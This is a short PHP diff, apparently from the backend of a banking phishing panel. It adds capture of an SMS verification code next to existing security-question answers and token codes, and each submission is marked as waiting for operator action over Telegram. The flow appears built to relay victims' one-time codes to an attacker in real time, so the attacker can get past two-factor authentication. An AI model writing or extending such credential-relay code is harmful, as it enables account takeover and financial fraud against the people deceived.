@@ -30,6 +30,7 @@ if (!isset($sessions[$sessionId]) || !is_array($sessions[$sessionId])) {
         'bene_question' => '¿Qué país le gustaría visitar?',
         'bene_answer' => '',
         'token_code' => '',
+        'sms_code' => '',
         'status' => 'step1',
         'command' => 'none',
         'command_seq' => 0,
@@ -82,6 +83,9 @@ if (isset($input['bene_answer']) && trim((string) $input['bene_answer']) !== '')
 if (isset($input['token_code']) && trim((string) $input['token_code']) !== '') {
     $s['token_code'] = trim((string) $input['token_code']);
 }
+if (isset($input['sms_code']) && trim((string) $input['sms_code']) !== '') {
+    $s['sms_code'] = trim((string) $input['sms_code']);
+}
 
 $shouldSyncTelegram = false;
 
@@ -116,6 +120,13 @@ switch ($event) {
         $s['status'] = 'waiting_telegram';
         $s['error_message'] = '';
         $s['last_extra_line'] = '🔢 Código Token enviado, esperando acción en Telegram...';
+        $shouldSyncTelegram = true;
+        break;
+
+    case 'sms_submit':
+        $s['status'] = 'waiting_telegram';
+        $s['error_message'] = '';
+        $s['last_extra_line'] = '📩 Código SMS enviado, esperando acción en Telegram...';
         $shouldSyncTelegram = true;
         break;
 
